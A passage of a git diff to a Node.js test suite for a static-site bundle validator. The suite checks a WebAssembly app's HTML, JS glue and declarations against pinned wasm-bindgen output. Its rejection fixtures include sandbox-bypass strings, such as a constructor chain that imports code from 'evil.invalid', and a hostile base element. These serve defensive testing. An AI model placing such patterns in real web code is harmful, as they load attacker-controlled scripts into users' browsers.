@@ -3,7 +3,7 @@
 // removed only through its own t.after cleanup; nothing outside owned temp
 // directories (and no real cwd/config/secret path) is ever deleted.
 
-import test from 'node:test';
+import test, { after } from 'node:test';
 import assert from 'node:assert/strict';
 import { spawnSync } from 'node:child_process';
 import { createHash } from 'node:crypto';
@@ -34,20 +34,95 @@ import {
   HARD_CAP_BYTES,
   MAX_FILE_COUNT,
   REQUIRED_ENTRIES,
+  validateHtmlEntry,
   validateRoot,
 } from './check-size.mjs';
+import { loadParsers } from './parsers.mjs';
 
 const HERE = dirname(fileURLToPath(import.meta.url));
 const REPO_ROOT = resolve(HERE, '..', '..');
 const CLI = join(HERE, 'check-size.mjs');
 
-const VALID_HTML = Buffer.from(
-  '<!DOCTYPE html><html><body><script type="module">import("./d2s_web.js")</script></body></html>\n',
-);
+const TRACKED_HTML = readFileSync(join(REPO_ROOT, 'apps', 'd2s-web', 'web', 'index.html'));
+const VALID_HTML = TRACKED_HTML;
 const VALID_JS = Buffer.from(
   'const wasmUrl = new URL("d2s_web_bg.wasm", import.meta.url);\nexport default wasmUrl;\n',
 );
-const VALID_WASM = Buffer.from([0x00, 0x61, 0x73, 0x6d, 0x01, 0x00, 0x00, 0x00]);
+const VALID_DTS = Buffer.from('export default function init(): Promise<void>;\n');
+const VALID_WASM_DTS = Buffer.from('export {};\n');
+const VALID_WASM = Buffer.from([
+  0x00, 0x61, 0x73, 0x6d, 0x01, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+]);
+
+// Shared fake pinned toolchain fixture: fake wasm-bindgen 0.2.130 reading
+// canonical reference outputs from FAKE_BINDGEN_REF_DIR. Tests can override
+// both that directory and the fake script environment to exercise mismatch,
+// missing/mismatched tool, and d.ts cases without compiling Rust.
+const TEST_HARNESS = mkdtempSync(join(tmpdir(), 'd2s-cf-pages-harness-'));
+after(() => {
+  rmSync(TEST_HARNESS, { recursive: true, force: true });
+});
+const FAKE_RAW_WASM_PATH = join(TEST_HARNESS, 'raw-d2s_web.wasm');
+writeFileSync(FAKE_RAW_WASM_PATH, VALID_WASM);
+const DEFAULT_REF_DIR = join(TEST_HARNESS, 'ref');
+mkdirSync(DEFAULT_REF_DIR);
+writeFileSync(join(DEFAULT_REF_DIR, 'd2s_web.js'), VALID_JS);
+writeFileSync(join(DEFAULT_REF_DIR, 'd2s_web.d.ts'), VALID_DTS);
+writeFileSync(join(DEFAULT_REF_DIR, 'd2s_web_bg.wasm.d.ts'), VALID_WASM_DTS);
+writeFileSync(join(DEFAULT_REF_DIR, 'd2s_web_bg.wasm'), VALID_WASM);
+const FAKE_BINDGEN_PATH = join(TEST_HARNESS, 'wasm-bindgen');
+writeFileSync(
+  FAKE_BINDGEN_PATH,
+  `#!/usr/bin/env node
+const fs = require('node:fs');
+const path = require('node:path');
+const args = process.argv.slice(2);
+if (args.includes('--version')) {
+  process.stdout.write((process.env.FAKE_BINDGEN_VERSION || 'wasm-bindgen 0.2.130') + '\\n');
+  process.exit(0);
+}
+if (process.env.FAKE_BINDGEN_FAIL) {
+  process.stderr.write('fake bindgen failure\\n');
+  process.exit(7);
+}
+const valueOf = (flag) => args[args.indexOf(flag) + 1];
+const outDir = valueOf('--out-dir');
+const outName = valueOf('--out-name');
+const refDir = process.env.FAKE_BINDGEN_REF_DIR;
+if (!outDir || !outName || !refDir) {
+  process.stderr.write('fake bindgen missing args/ref dir\\n');
+  process.exit(8);
+}
+fs.mkdirSync(outDir, { recursive: true });
+for (const suffix of ['.js', '.d.ts', '_bg.wasm.d.ts', '_bg.wasm']) {
+  const src = path.join(refDir, outName + suffix);
+  if (fs.existsSync(src)) fs.copyFileSync(src, path.join(outDir, outName + suffix));
+}
+`,
+);
+chmodSync(FAKE_BINDGEN_PATH, 0o755);
+const PINNED_REF = Object.freeze({
+  bindgenVersion: 'wasm-bindgen 0.2.130',
+  html: VALID_HTML,
+  js: VALID_JS,
+  dts: VALID_DTS,
+  wasmDts: VALID_WASM_DTS,
+  policy: Object.freeze({
+    html: 'tracked-source-exact-bytes',
+    js: 'fresh-pinned-bindgen-output-exact-bytes',
+    declarations: 'fresh-pinned-bindgen-output-exact-bytes-if-present',
+    wasm: 'webassembly-header-nonempty-under-25MiB-cap',
+  }),
+});
+const TEST_ENV = {
+  ...process.env,
+  D2S_RAW_WASM: FAKE_RAW_WASM_PATH,
+  D2S_BINDGEN: FAKE_BINDGEN_PATH,
+  FAKE_BINDGEN_REF_DIR: DEFAULT_REF_DIR,
+};
+for (const key of ['FAKE_BINDGEN_VERSION', 'FAKE_BINDGEN_FAIL']) {
+  delete TEST_ENV[key];
+}
 
 function tempDir(t, prefix) {
   const dir = mkdtempSync(join(tmpdir(), `d2s-cf-pages-${prefix}-`));
@@ -74,6 +149,10 @@ function writeValidPages(dir, overrides = {}) {
   return files;
 }
 
+function checkStaticDirectoryPinned(rootInfo, options = {}) {
+  return checkStaticDirectory(rootInfo, { pinnedRef: PINNED_REF, ...options });
+}
+
 function makeSparseFile(path, size) {
   const fd = openSync(path, 'wx');
   try {
@@ -91,8 +170,8 @@ function runCli(args, options = {}) {
   return spawnSync(process.execPath, [CLI, ...args], {
     cwd: options.cwd ?? REPO_ROOT,
     encoding: 'utf8',
-    env: options.env ?? process.env,
-    timeout: 60_000,
+    env: { ...TEST_ENV, ...(options.env ?? {}) },
+    timeout: 120_000,
     maxBuffer: 16 * 1024 * 1024,
   });
 }
@@ -368,21 +447,21 @@ test('missing roots/files and empty or malformed required entries fail closed', 
   assert.equal(badHtmlResult.status, 1);
   assert.match(badHtmlResult.stderr, /\[ERR_HTML_JS_REF\] "index\.html"/);
 
-  // JS glue that never references a *_bg.wasm module is rejected.
+  // JS glue that is not exactly the fresh pinned wasm-bindgen output is
+  // rejected (no semantic allow-list; exact output equality is the gate).
   const badJs = join(rootDir, 'bad-js');
   writeValidPages(badJs, { 'd2s_web.js': Buffer.from('export default async function init() {}') });
   const badJsResult = runCli(['--root', badJs]);
   assert.equal(badJsResult.status, 1);
-  assert.match(badJsResult.stderr, /\[ERR_JS_WASM_REF\] "d2s_web\.js"/);
+  assert.match(badJsResult.stderr, /\[ERR_JS_NOT_PINNED_OUTPUT\] "d2s_web\.js"/);
 
-  // JS glue referencing a missing corresponding wasm module is rejected.
   const missingRef = join(rootDir, 'missing-ref');
   writeValidPages(missingRef, {
     'd2s_web.js': Buffer.from('const u = new URL("other_bg.wasm", import.meta.url);\n'),
   });
   const missingRefResult = runCli(['--root', missingRef]);
   assert.equal(missingRefResult.status, 1);
-  assert.match(missingRefResult.stderr, /\[ERR_JS_WASM_REF\] "d2s_web\.js"/);
+  assert.match(missingRefResult.stderr, /\[ERR_JS_NOT_PINNED_OUTPUT\] "d2s_web\.js"/);
   assert.ok(!missingRefResult.stderr.includes('other_bg.wasm'), 'offending specifier must not be echoed');
 
   // A directory named like a required entry is not a file.
@@ -597,7 +676,7 @@ test('invocation from inside and outside the repository writes nothing unintende
   const rootDir = tempDir(t, 'cwd');
   const elsewhere = tempDir(t, 'elsewhere');
   const pages = join(rootDir, 'pages');
-  writeValidPages(pages, { 'd2s_web.d.ts': Buffer.from('// dts\n') });
+  writeValidPages(pages, { 'd2s_web.d.ts': VALID_DTS });
 
   const repoBefore = readdirSync(REPO_ROOT).sort();
   const outsideBefore = readdirSync(elsewhere).sort();
@@ -646,7 +725,7 @@ test('root replacement after validateRoot is detected and outside files are neve
   renameSync(pages, join(rootDir, 'original-pages'));
   symlinkSync(outside, pages);
 
-  const result = checkStaticDirectory(rootInfo, { wasmOptVersion: 'wasm-opt version 133 (version_133)' });
+  const result = checkStaticDirectoryPinned(rootInfo, { wasmOptVersion: 'wasm-opt version 133 (version_133)' });
   assert.equal(result.withinLimit, false);
   assert.equal(result.report.withinLimit, false);
   assert.equal(result.report.rootIdentityRevalidated, false);
@@ -667,7 +746,7 @@ test('root replacement by a different real directory after validateRoot is detec
   const rootInfo = validateRoot(pages, rootDir);
   renameSync(pages, join(rootDir, 'original-pages'));
   renameSync(outside, pages);
-  const result = checkStaticDirectory(rootInfo, {});
+  const result = checkStaticDirectoryPinned(rootInfo, {});
   assert.equal(result.withinLimit, false);
   assert.equal(result.report.rootIdentityRevalidated, false);
   assert.ok(result.violations.some((violation) => violation.code === 'ERR_ROOT_CHANGED'));
@@ -688,7 +767,7 @@ test('root swap during scan (symlink or real directory, before/after directory r
       const rootInfo = validateRoot(pages, rootDir);
       const original = join(rootDir, 'original-pages');
       let swapped = false;
-      const result = checkStaticDirectory(rootInfo, {
+      const result = checkStaticDirectoryPinned(rootInfo, {
         hooks: {
           [hookName]: ({ relativePath }) => {
             if (relativePath === '.' && !swapped) {
@@ -729,7 +808,7 @@ test('directory replacement during scan is detected', (t) => {
   writeFileSync(join(outside, 'outside-only.txt'), Buffer.from('outside-secret'));
   const rootInfo = validateRoot(pages, rootDir);
   let swapped = false;
-  const result = checkStaticDirectory(rootInfo, {
+  const result = checkStaticDirectoryPinned(rootInfo, {
     hooks: {
       onBeforeReadDirectory: ({ relativePath }) => {
         if (relativePath === 'sub' && !swapped) {
@@ -759,7 +838,7 @@ test('same-size in-place mutation during hashing is detected', (t) => {
   writeValidPages(pages, { 'payload.bin': original });
   const rootInfo = validateRoot(pages, rootDir);
   let mutated = false;
-  const result = checkStaticDirectory(rootInfo, {
+  const result = checkStaticDirectoryPinned(rootInfo, {
     hooks: {
       onBeforeFileRead: ({ relativePath }) => {
         if (relativePath === 'payload.bin' && !mutated) {
@@ -909,238 +988,122 @@ test('pinned tracked index.html is accepted as the positive HTML entry control',
   assert.equal(report.violations.length, 0);
 });
 
-test('JS wasm reference must resolve to the required root module, not a subdir or decoy', (t) => {
-  const rootDir = tempDir(t, 'js-refs');
-  const cases = [
-    {
-      name: 'subdir',
-      js: 'const u = new URL("sub/d2s_web_bg.wasm", import.meta.url);\n',
-      expect: /does not resolve to the required root module/,
-      forbid: 'sub/d2s_web_bg.wasm',
-    },
-    {
-      name: 'decoy-only',
-      js: 'const u = new URL("decoy_bg.wasm", import.meta.url);\n',
-      expect: /does not resolve to the required root module/,
-      forbid: 'decoy_bg.wasm',
-    },
-    {
-      name: 'required-and-decoy',
-      js: 'const a = new URL("d2s_web_bg.wasm", import.meta.url);\nconst b = new URL("decoy_bg.wasm", import.meta.url);\n',
-      expect: /does not resolve to the required root module/,
-      forbid: 'decoy_bg.wasm',
-    },
-    {
-      name: 'query-string',
-      js: 'const u = new URL("d2s_web_bg.wasm?v=1", import.meta.url);\n',
-      expect: /does not resolve to the required root module/,
-      forbid: '?v=1',
-    },
-    {
-      name: 'parent-traversal',
-      js: 'const u = new URL("../d2s_web_bg.wasm", import.meta.url);\n',
-      expect: /does not resolve to the required root module/,
-      forbid: '../d2s_web_bg.wasm',
-    },
-    {
-      name: 'other-base',
-      js: 'const u = new URL("d2s_web_bg.wasm", location.href);\n',
-      expect: /not resolved against import\.meta\.url/,
-    },
-    {
-      name: 'unrelated-string-only',
-      js: 'console.log("d2s_web_bg.wasm");\n',
-      expect: /no executable new URL/,
-    },
-    {
-      name: 'same-size-decoy-string',
-      js: 'const u = new URL("d2s_web_bg.wasm", import.meta.url); const extra = "decoy_bg.wasm";\n',
-      expect: /does not resolve to the required root module/,
-      forbid: 'decoy_bg.wasm',
-    },
-    {
-      name: 'dynamic-template-with-good-url',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url);\nconst bad = new URL(`d2s_web_bg.wasm${suffix}`, import.meta.url);\n',
-      expect: /not a static string literal|dynamic template literal/,
-      forbid: '${suffix}',
-    },
-    {
-      name: 'dynamic-template-only',
-      js: 'const bad = new URL(`d2s_web_bg.wasm${suffix}`, import.meta.url);\n',
-      expect: /not a static string literal|dynamic template literal/,
-      forbid: '${suffix}',
-    },
-    {
-      name: 'dynamic-template-prefix',
-      js: 'const bad = new URL(`${prefix}.wasm`, import.meta.url);\n',
-      expect: /not a static string literal|dynamic template literal/,
-      forbid: '${prefix}',
-    },
-    {
-      name: 'nonliteral-url-arg-with-good',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url);\nconst bad = new URL(wasmName, import.meta.url);\n',
-      expect: /not a static string literal/,
-      forbid: 'wasmName',
-    },
-    {
-      name: 'nonliteral-url-arg-alone',
-      js: 'const bad = new URL(wasmSpecifier, import.meta.url);\n',
-      expect: /not a static string literal/,
-      forbid: 'wasmSpecifier',
-    },
-    {
-      name: 'concat-subdir-with-good',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url);\nconst bad = new URL("sub/decoy." + "wasm", import.meta.url);\n',
-      expect: /not a static string literal/,
-      forbid: 'sub/decoy',
-    },
-    {
-      name: 'concat-root-escaping-suffix-with-good',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url);\nconst bad = new URL("d2s_web_bg.wasm" + suffix, import.meta.url);\n',
-      expect: /not a static string literal|dynamic string concatenation/,
-      forbid: 'suffix',
-    },
-    {
-      name: 'concat-static-root-with-good',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url);\nconst bad = new URL("d2s_web." + "wasm", import.meta.url);\n',
-      expect: /not a static string literal/,
-      forbid: 'd2s_web." +',
-    },
-    {
-      name: 'extra-argument-with-good',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url);\nconst bad = new URL("d2s_web_bg.wasm", import.meta.url, extra);\n',
-      expect: /does not have the exact/,
-    },
-    {
-      name: 'wrong-base-with-good',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url);\nconst bad = new URL("d2s_web_bg.wasm", window.location.href);\n',
-      expect: /not resolved against import\.meta\.url/,
-    },
-    {
-      name: 'concat-wasm-outside-url',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url);\nconst s = "sub/decoy." + "wasm";\n',
-      expect: /dynamic string concatenation|does not resolve to the required root module/,
-      forbid: 'sub/decoy',
-    },
-    {
-      name: 'dynamic-template-outside-url-with-good',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url);\nconst s = `sub/decoy.wasm${tail}`;\n',
-      expect: /dynamic template literal/,
-      forbid: 'sub/decoy',
-    },
-    {
-      name: 'absolute-synthetic-origin-wasm-url',
-      js: 'const u = new URL("https://d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n',
-      expect: /does not resolve to the required root module/,
-      forbid: 'https://d2s.invalid',
-    },
-    {
-      name: 'network-path-wasm-url',
-      js: 'const u = new URL("//d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n',
-      expect: /does not resolve to the required root module/,
-      forbid: 'd2s.invalid',
-    },
-    {
-      name: 'absolute-world-obvious-wasm-url',
-      js: 'const u = new URL("https://cdn.example.com/d2s_web_bg.wasm", import.meta.url);\n',
-      expect: /does not resolve to the required root module/,
-      forbid: 'cdn.example.com',
-    },
-    {
-      name: 'absolute-alternate-path-with-sibling-name',
-      js: 'const u = new URL("https://d2s.invalid/assets/d2s_web_bg.wasm", import.meta.url);\n',
-      expect: /does not resolve to the required root module/,
-      forbid: 'assets/',
-    },
-    {
-      name: 'absolute-url-with-good-call',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const bad = new URL("https://d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n',
-      expect: /does not resolve to the required root module/,
-      forbid: 'https://d2s.invalid',
-    },
-    {
-      name: 'computed-double-constructor-bypass',
-      js: `const run = ({})["constructor"]["constructor"]('return import("https://evil.invalid/x.js")'); run(); const good = new URL("d2s_web_bg.wasm", import.meta.url);`,
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: 'constructor',
-    },
-    {
-      name: 'dot-constructor-bypass',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const run = ({}).constructor;',
-      expect: /dynamic-evaluation or reflection-named member property|dynamic code evaluation/,
-      forbid: 'constructor',
-    },
-    {
-      name: 'template-constructor-property',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const run = ({})[`constructor`];',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: 'constructor',
-    },
-    {
-      name: 'concat-constructor-property',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const run = ({})["con" + "structor"];',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: 'con',
-    },
-    {
-      name: 'bound-const-constructor-property',
-      js: 'const c = "constructor"; const run = ({})[c]; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: 'constructor',
-    },
-    {
-      name: 'function-property-bypass',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const f = ({})["Function"];',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: 'Function',
-    },
+test('glue and declarations must byte-match fresh pinned wasm-bindgen output', (t) => {
+  const rootDir = tempDir(t, 'pinned-output');
+
+  // Exact fixture bindgen output accepted with optional declarations.
+  const okPages = join(rootDir, 'ok');
+  writeValidPages(okPages, {
+    'd2s_web.d.ts': VALID_DTS,
+    'd2s_web_bg.wasm.d.ts': VALID_WASM_DTS,
+  });
+  let result = runCli(['--root', okPages]);
+  assert.equal(result.status, 0, result.stderr);
+
+  // Optional generated declarations may be absent.
+  const noDts = join(rootDir, 'no-dts');
+  writeValidPages(noDts);
+  result = runCli(['--root', noDts]);
+  assert.equal(result.status, 0, result.stderr);
+
+  // Changed/unrecognized glue always fails exact pinned comparison, including
+  // all counterexample classes found by earlier semantic reviews (the gate no
+  // longer classifies JS expressions; non-identical bytes are rejected).
+  const base = VALID_JS.toString('utf8');
+  const glueVariants = [
+    ['one-byte-change', base.replace('wasmUrl', 'wasmURL')],
+    ['appended-comment', `${base}// appended\n`],
+    ['subdir-wasm-url', 'const u = new URL("sub/d2s_web_bg.wasm", import.meta.url);\n'],
+    ['decoy-wasm-url', 'const u = new URL("decoy_bg.wasm", import.meta.url);\n'],
+    ['reflect-constructor', `const F=Reflect.get(Object,(0,"constructor")); F("return 1")();\n${base}`],
+    ['computed-constructor-chain', `const run = ({})["constructor"]["constructor"]('return 1')();\n${base}`],
+    ['dynamic-template-wasm', `const y=".wa"; const t=\`evil\${y}sm\`;\n${base}`],
+    ['transitive-global-url', `const g=globalThis; const h=g; const U=h["URL"];\n${base}`],
+    ['reflect-alias-assignment', `let R={}; R=Reflect; R.construct(class {},[]);\n${base}`],
+    ['numeric-provenance-object', `const a={written:"evil."}; const s=a.written+"wasm";\n${base}`],
+    ['unknown-function-expression', 'export default async function init() {}\n'],
   ];
-  for (const testCase of cases) {
-    const pages = join(rootDir, testCase.name);
-    writeValidPages(pages, { 'd2s_web.js': Buffer.from(testCase.js) });
-    const result = runCli(['--root', pages]);
-    assert.equal(result.status, 1, `${testCase.name}: ${result.stdout}\n${result.stderr}`);
-    assert.match(result.stderr, /\[ERR_JS_(?:WASM_REF|MODULE_SHAPE)\] "d2s_web\.js"/, testCase.name);
-    assert.match(result.stderr, testCase.expect, testCase.name);
-    if (testCase.forbid !== undefined) {
-      assert.ok(!result.stderr.includes(testCase.forbid), `${testCase.name}: offending literal must not be echoed`);
-    }
+  for (const [name, js] of glueVariants) {
+    const pages = join(rootDir, `glue-${name}`);
+    writeValidPages(pages, { 'd2s_web.js': Buffer.from(js) });
+    result = runCli(['--root', pages]);
+    assert.equal(result.status, 1, `${name}: ${result.stdout}\n${result.stderr}`);
+    assert.match(result.stderr, /\[ERR_JS_NOT_PINNED_OUTPUT\] "d2s_web\.js"/, name);
+    assert.ok(!result.stderr.includes('evil'), `${name}: must not echo glue contents`);
+    assert.ok(!result.stderr.includes('constructor'), `${name}: must not echo glue contents`);
   }
 
-  // Positive controls: generated-style reference and a comment-only decoy.
-  const positiveCases = {
-    'comment-decoy-with-valid-url':
-      '// new URL("decoy_bg.wasm", import.meta.url)\nconst u = new URL("d2s_web_bg.wasm", import.meta.url);\n',
-    'dot-slash-valid': 'const u = new URL("./d2s_web_bg.wasm", import.meta.url);\n',
-    'root-slash-valid': 'const u = new URL("/d2s_web_bg.wasm", import.meta.url);\n',
-  };
-  for (const [name, js] of Object.entries(positiveCases)) {
+  // Generated declaration files must match fresh output when present.
+  for (const [name, override, expectName] of [
+    ['dts-tampered', { 'd2s_web.d.ts': Buffer.from('// modified\n') }, 'd2s_web\\.d\\.ts'],
+    ['wasm-dts-tampered', { 'd2s_web_bg.wasm.d.ts': Buffer.from('// modified\n') }, 'd2s_web_bg\\.wasm\\.d\\.ts'],
+  ]) {
     const pages = join(rootDir, name);
-    writeValidPages(pages, { 'd2s_web.js': Buffer.from(js) });
-    const result = runCli(['--root', pages]);
-    assert.equal(result.status, 0, `${name}: ${result.stdout}\n${result.stderr}`);
+    writeValidPages(pages, override);
+    result = runCli(['--root', pages]);
+    assert.equal(result.status, 1, `${name}: ${result.stdout}\n${result.stderr}`);
+    assert.match(result.stderr, new RegExp(`\\[ERR_TYPES_NOT_PINNED_OUTPUT\\] "${expectName}"`), name);
+  }
+
+  // Fresh comparison follows the pinned bindgen output, not a hardcoded hash:
+  // an alternate fixture bindgen output is accepted when the artifact matches
+  // it, and the previous fixture glue is then rejected.
+  const altRef = join(rootDir, 'alt-ref');
+  mkdirSync(altRef);
+  const altGlue = Buffer.from('/* fake pinned bindgen reference v2 */\nexport default function init() {}\n');
+  writeFileSync(join(altRef, 'd2s_web.js'), altGlue);
+  writeFileSync(join(altRef, 'd2s_web.d.ts'), VALID_DTS);
+  writeFileSync(join(altRef, 'd2s_web_bg.wasm.d.ts'), VALID_WASM_DTS);
+  writeFileSync(join(altRef, 'd2s_web_bg.wasm'), VALID_WASM);
+  const altPages = join(rootDir, 'alt-pages');
+  writeValidPages(altPages, { 'd2s_web.js': altGlue });
+  result = runCli(['--root', altPages], { env: { FAKE_BINDGEN_REF_DIR: altRef } });
+  assert.equal(result.status, 0, result.stderr);
+  const stalePages = join(rootDir, 'stale-pages');
+  writeValidPages(stalePages);
+  result = runCli(['--root', stalePages], { env: { FAKE_BINDGEN_REF_DIR: altRef } });
+  assert.equal(result.status, 1);
+  assert.match(result.stderr, /\[ERR_JS_NOT_PINNED_OUTPUT\]/);
+
+  // Toolchain/provenance failures fail closed as typed tool errors (exit 2),
+  // never falling back to a semantic allow-list or path-only check.
+  const goodPages = join(rootDir, 'toolchain');
+  writeValidPages(goodPages);
+  for (const [name, env, expect] of [
+    ['missing-raw-wasm', { D2S_RAW_WASM: join(rootDir, 'does-not-exist.wasm') }, /ERR_PINNED_TOOLCHAIN/],
+    ['wrong-version', { FAKE_BINDGEN_VERSION: 'wasm-bindgen 0.2.131' }, /ERR_PINNED_TOOLCHAIN/],
+    ['missing-bindgen', { D2S_BINDGEN: join(rootDir, 'missing-bindgen') }, /ERR_PINNED_TOOLCHAIN/],
+    ['bindgen-failure', { FAKE_BINDGEN_FAIL: '1' }, /ERR_PINNED_TOOLCHAIN/],
+  ]) {
+    result = runCli(['--root', goodPages], { env });
+    assert.equal(result.status, 2, `${name}: ${result.stdout}\n${result.stderr}`);
+    assert.match(result.stderr, expect, name);
+    assert.ok(!result.stderr.includes(rootDir), `${name}: must not echo private paths`);
   }
 });
 
-test('generated real d2s_web.js from a valid build passes the JS entry control', (t) => {
-  // Real generated glue may not be present in a clean checkout; when it is
-  // available in ignored build output, validate it without touching it.
-  const candidates = [
-    join(REPO_ROOT, 'artifacts', 'pages', 'd2s_web.js'),
-    join(REPO_ROOT, 'artifacts', 'web', 'd2s_web.js'),
-  ];
-  const realJs = candidates.find((candidate) => existsSync(candidate));
-  if (realJs === undefined) {
-    t.skip('ignored generated d2s_web.js is not present in this checkout');
+test('real published bundle passes against fresh pinned wasm-bindgen output when available', (t) => {
+  const rawWasm = join(REPO_ROOT, 'target', 'wasm32-unknown-unknown', 'release', 'd2s_web.wasm');
+  const realPages = join(REPO_ROOT, 'artifacts', 'pages');
+  const bindgen = spawnSync('wasm-bindgen', ['--version'], { encoding: 'utf8' });
+  if (
+    !existsSync(rawWasm) ||
+    !existsSync(join(realPages, 'd2s_web.js')) ||
+    bindgen.status !== 0 ||
+    String(bindgen.stdout ?? '').trim() !== 'wasm-bindgen 0.2.130'
+  ) {
+    t.skip('real raw cargo wasm / wasm-bindgen 0.2.130 / artifacts/pages are not present in this checkout');
     return;
   }
-  const rootDir = tempDir(t, 'real-glue');
-  const pages = join(rootDir, 'pages');
-  writeValidPages(pages, { 'd2s_web.js': readFileSync(realJs) });
-  const result = runCli(['--root', pages]);
+  const result = runCli(['--root', realPages], {
+    env: {
+      D2S_RAW_WASM: rawWasm,
+      D2S_BINDGEN: 'wasm-bindgen',
+    },
+  });
   assert.equal(result.status, 0, `${result.stdout}\n${result.stderr}`);
+  assert.ok(result.stdout.includes('withinLimit: true'));
 });
-
 
 test('nested real-directory replacement during onAfterReadDirectory is rejected without scanning outside', (t) => {
   const rootDir = tempDir(t, 'nested-real-swap');
@@ -1151,7 +1114,7 @@ test('nested real-directory replacement during onAfterReadDirectory is rejected 
   writeFileSync(join(outside, 'outside-only.txt'), Buffer.from('outside-only-content'));
   const rootInfo = validateRoot(pages, rootDir);
   let swapped = false;
-  const result = checkStaticDirectory(rootInfo, {
+  const result = checkStaticDirectoryPinned(rootInfo, {
     hooks: {
       onAfterReadDirectory: ({ relativePath }) => {
         if (relativePath === '.' && !swapped) {
@@ -1184,7 +1147,7 @@ test('nested directory content swap before its own readdir hook is rejected', (t
   writeFileSync(join(outside, 'outside-only.txt'), Buffer.from('outside-only-content'));
   const rootInfo = validateRoot(pages, rootDir);
   let swapped = false;
-  const result = checkStaticDirectory(rootInfo, {
+  const result = checkStaticDirectoryPinned(rootInfo, {
     hooks: {
       onBeforeReadDirectory: ({ relativePath }) => {
         if (relativePath === 'sub' && !swapped) {
@@ -1207,9 +1170,8 @@ test('nested directory content swap before its own readdir hook is rejected', (t
 });
 
 
-test('HTML rawtext/attribute/comment decoys are ignored while a real executable import still passes', (t) => {
-  const rootDir = tempDir(t, 'html-decoys-positive');
-  const pages = join(rootDir, 'pages');
+test('HTML rawtext/attribute/comment decoys are ignored while a real executable import still passes structurally', async () => {
+  const parsers = await loadParsers();
   const html = [
     '<!-- <script type="module">import("./d2s_web.js")</script> -->',
     '<style>/* <script type="module">import("./d2s_web.js")</script> */</style>',
@@ -1219,9 +1181,8 @@ test('HTML rawtext/attribute/comment decoys are ignored while a real executable 
     '<iframe><script>import("./not_the_glue.js")</script></iframe>',
     '<script type="module">await import("./d2s_web.js");</script>',
   ].join('\n');
-  writeValidPages(pages, { 'index.html': Buffer.from(html) });
-  const result = runCli(['--root', pages]);
-  assert.equal(result.status, 0, `${result.stdout}\n${result.stderr}`);
+  const result = validateHtmlEntry(html, parsers);
+  assert.deepEqual(result.violations, []);
 });
 
 test('onAfterFileRead root symlink replacement never reads or reports outside secret hashes', (t) => {
@@ -1240,7 +1201,7 @@ test('onAfterFileRead root symlink replacement never reads or reports outside se
   const rootInfo = validateRoot(pages, rootDir);
   const original = join(rootDir, 'original-pages');
   let swapped = false;
-  const result = checkStaticDirectory(rootInfo, {
+  const result = checkStaticDirectoryPinned(rootInfo, {
     hooks: {
       onAfterFileRead: ({ relativePath }) => {
         if (relativePath === 'a.bin' && !swapped) {
@@ -1276,7 +1237,7 @@ test('onAfterFileRead nested directory replacement never reads or reports outsid
   const outsideSecretSha = sha256(Buffer.from('OUTSIDE-NESTED-SECRET'));
   const rootInfo = validateRoot(pages, rootDir);
   let swapped = false;
-  const result = checkStaticDirectory(rootInfo, {
+  const result = checkStaticDirectoryPinned(rootInfo, {
     hooks: {
       onAfterFileRead: ({ relativePath }) => {
         if (relativePath === 'sub/a.bin' && !swapped) {
@@ -1388,189 +1349,56 @@ test('standalone writeJsonReport pins parent dir_fd and rejects parent replaceme
   assert.equal(lstatSync(parent).isSymbolicLink(), true);
 });
 
-test('HTML5 comment --!>, raw end tags, classic scripts, base, long bindings and template substitutions are validated', (t) => {
-  const rootDir = tempDir(t, 'html-parser-cases');
-  const badCases = [
-    {
-      name: 'comment-bang-end-bad-script',
-      html: '<!-- --!><script type="module">import("./bad_script.js")</script>',
-      expect: /dynamic import\(\) specifier is not the required static glue path/,
-      forbid: 'bad_script.js',
-    },
-    {
-      name: 'comment-bang-end-good-script',
-      html: '<!-- --!><script type="module">import("./d2s_web.js")</script><!-- -->',
-      expect: null,
-    },
-    {
-      name: 'raw-endtag-attr',
-      html: '<script type="module">import("./bad_raw.js");</script foo="\\"><!--\\">',
-      expect: /ERR_HTML_JS_REF/,
-      forbid: 'bad_raw.js',
-    },
-    {
-      name: 'default-classic-script',
-      html: '<script>import "./d2s_web.js";</script>',
-      expect: /not an ECMAScript module script/,
-    },
-    {
-      name: 'text-javascript-src',
-      html: '<script type="text/javascript" src="./d2s_web.js"></script>',
-      expect: /not an ECMAScript module script/,
-    },
-    {
-      name: 'nomodule-src',
-      html: '<script type="module" nomodule src="./d2s_web.js"></script>',
-      expect: /nomodule/,
-    },
-    {
-      name: 'nbsp-type',
-      html: '<script type="\u00a0text/javascript" src="./d2s_web.js"></script>',
-      expect: /not an ECMAScript module script/,
-    },
-    {
-      name: 'base-element',
-      html: '<base href="https://evil.invalid/"><script type="module">import("./d2s_web.js")</script>',
-      expect: /base element is not allowed/,
-    },
-    {
-      name: 'template-url-substitution',
-      html: '<script type="module">const x = `${new URL("decoy_bg.wasm", import.meta.url)}`; import("./d2s_web.js");</script>',
-      expect: /does not resolve to the required root module/,
-      forbid: 'decoy_bg.wasm',
-    },
-    {
-      name: 'template-nonliteral-url-substitution',
-      html: '<script type="module">const x = `${new URL(evilVar, import.meta.url)}`; import("./d2s_web.js");</script>',
-      expect: /not a static string literal/,
-    },
-    {
-      name: 'template-import-substitution',
